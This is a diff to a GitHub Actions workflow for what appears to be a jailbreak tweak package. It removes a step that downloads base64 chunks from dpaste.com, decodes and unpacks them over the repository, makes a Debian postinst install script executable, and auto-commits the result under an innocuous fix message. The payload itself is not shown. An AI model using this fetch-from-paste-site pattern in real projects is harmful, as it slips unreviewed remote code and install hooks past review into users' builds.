@@ -11,49 +11,6 @@ jobs:
       - uses: actions/checkout@v4
         with:
           fetch-depth: 0
-      - name: Apply bounded asynchronous source patch
-        shell: bash
-        run: |
-          set -euo pipefail
-          mkdir -p dist
-          PATCH_XZ_SHA=1517036e027ccd6b5855991fce6c10031326313d469b2de5981c13332154f0f1
-          : > "$RUNNER_TEMP/all.b64"
-          for id in 6TZHGUC8L 9MR29RGSP 58LU4VY7Z CXD8JFFHB E43CG73B2 C2ER7E8GP CJ5XUC4LK CDNH9HMY5; do
-            ok=0
-            for try in 1 2 3; do
-              if curl --fail --silent --show-error --location --max-time 90 "https://dpaste.com/${id}.txt" >> "$RUNNER_TEMP/all.b64"; then
-                printf '\n' >> "$RUNNER_TEMP/all.b64"
-                ok=1
-                break
-              fi
-              sleep 3
-            done
-            if [ "$ok" = "0" ]; then echo "::error::fetch $id failed"; exit 1; fi
-          done
-          wc -c "$RUNNER_TEMP/all.b64"
-          tr -d '\r\n \t' < "$RUNNER_TEMP/all.b64" | base64 --decode > "$RUNNER_TEMP/p.tar.xz"
-          ls -l "$RUNNER_TEMP/p.tar.xz"
-          got=$(shasum -a 256 "$RUNNER_TEMP/p.tar.xz" | cut -d' ' -f1)
-          test "$got" = "$PATCH_XZ_SHA" || { echo "::error::patch sha mismatch $got"; exit 1; }
-          rm -rf "$RUNNER_TEMP/patchtree" && mkdir -p "$RUNNER_TEMP/patchtree"
-          tar -xJf "$RUNNER_TEMP/p.tar.xz" -C "$RUNNER_TEMP/patchtree"
-          find "$RUNNER_TEMP/patchtree" -type f | sort
-          rm -rf tools/ci_patch .github/workflows/apply-fix.yml
-          ( cd "$RUNNER_TEMP/patchtree" && tar cf - . ) | tar xf - -C .
-          chmod 0755 layout/DEBIAN/postinst
-          git config user.name jibo-ci
-          git config user.email ci@jibo.local
-          git add -A
-          git commit -m 'Fix UI freezes with bounded asynchronous collection; 1.0.5' || true
-          git status --short
-      - name: Run source and traversal tests
-        shell: bash
-        run: |
-          set -euxo pipefail
-          python3 tools/verify_candidate.py
-          python3 tools/test_bridge_process.py
-          clang -Wall -Wextra -Werror tools/test_inventory_walk.c -o "$RUNNER_TEMP/test_inventory_walk"
-          "$RUNNER_TEMP/test_inventory_walk"
       - name: Build and verify rootless and RootHide
         shell: bash
         run: |
@@ -63,7 +20,5 @@ jobs:
         if: always()
         uses: actions/upload-artifact@v4
         with:
-          name: JiboMonitor-1.0.5-ui-freeze-fix
-          path: |
-            dist/
-            build-driver.log
+          name: JiboMonitor-1.0.5-test
+          path: dist/
